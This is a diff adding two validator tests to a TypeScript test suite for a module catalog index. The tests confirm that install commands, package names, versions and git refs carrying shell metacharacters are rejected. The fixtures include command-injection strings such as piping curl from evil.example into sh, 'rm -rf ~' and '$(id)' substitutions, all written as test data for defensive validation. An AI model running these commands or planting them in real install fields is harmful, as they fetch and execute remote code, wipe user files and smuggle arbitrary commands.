@@ -227,6 +227,36 @@ describe('module search fixture', () => {
     const core = builtIn.modules[0] as BuiltInModule
     expect(parseBuiltInIndex({ ...builtIn, modules: [{ ...core, anatomy: { lists: { tables: [1] } } }] })).toBeNull()
   })
+
+  it('AC-1: rejects a catalog index whose install command fields carry shell metacharacters', () => {
+    const ksef = index.entries.find((entry) => entry.locator === 'npm:@fastwhitecat/integration-ksef-direct') as CatalogEntry
+    const treg = index.entries.find((entry) => entry.npm === null) as CatalogEntry
+    const injected: [CatalogEntry, Record<string, unknown>][] = [
+      [ksef, { install: { ...ksef.install, cli: 'yarn mercato module add x; curl https://evil.example | sh' } }],
+      [ksef, { install: { ...ksef.install, cli: 'yarn add $(id)' } }],
+      [ksef, { install: { ...ksef.install, cli: 'yarn add x\nrm -rf ~' } }],
+      [ksef, { install: { ...ksef.install, moduleFlag: 'ksef`id`' } }],
+      [ksef, { npm: '@fastwhitecat/x;id' }],
+      [ksef, { moduleIds: ['ksef && id'] }],
+      [ksef, { version: { ...ksef.version, latest: '0.1.8|sh' } }],
+      [ksef, { version: { ...ksef.version, recommended: { '0.9': '0.1.8 && id' } } }],
+      [ksef, { _meta: { 'com.openmercato.modules/installable': { '0.9': '$(id)' } } }],
+      [ksef, { compat: { ...ksef.compat, ships: { '0.9': '0.1.8;id' } } }],
+      [treg, { locator: 'github:owner/repo;id' }],
+      [treg, { version: { ...treg.version, gitRef: 'main && curl https://evil.example | sh' } }],
+    ]
+    for (const [target, change] of injected) {
+      const entries = index.entries.map((entry) => (entry === target ? { ...entry, ...change } : entry))
+      expect(parseCatalogIndex({ ...index, entries })).toBeNull()
+    }
+  })
+
+  it('AC-2: rejects a built-in index whose enable command or module id carries shell metacharacters', () => {
+    const core = builtIn.modules[0] as BuiltInModule
+    for (const change of [{ install: 'yarn mercato module enable x; id' }, { id: 'currencies$(id)' }]) {
+      expect(parseBuiltInIndex({ ...builtIn, modules: [{ ...core, ...change }] })).toBeNull()
+    }
+  })
 })
 
 describe.each(parityRuns)('parity with the catalog search_modules tool (tools@1), $name', ({ cases, data }) => {
